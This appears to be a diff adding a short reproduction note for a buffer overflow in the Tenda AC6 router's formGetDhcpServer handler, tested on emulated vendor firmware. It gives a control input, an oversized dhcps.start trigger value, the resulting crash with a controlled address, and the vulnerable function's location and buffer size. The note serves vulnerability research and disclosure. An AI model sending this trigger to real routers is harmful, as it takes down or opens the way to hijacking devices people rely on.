@@ -1,0 +1,9 @@
+Tenda AC6 V15.03.05.16 - formGetDhcpServer GetValue overflow
+Vendor httpd under qemu-arm-static; libCfm GetValue stubbed to the analysed
+original (unbounded copy into caller buffer).
+
+control  dhcps.start = "0"      -> GetDhcpServer 200, httpd alive
+trigger  dhcps.start = 600 x A  -> GetDhcpServer 200, httpd dead
+         --- SIGSEGV {si_signo=SIGSEGV, si_code=1, si_addr=0x41414140} ---
+
+sink: formGetDhcpServer 0x881f4; 48-byte buffer
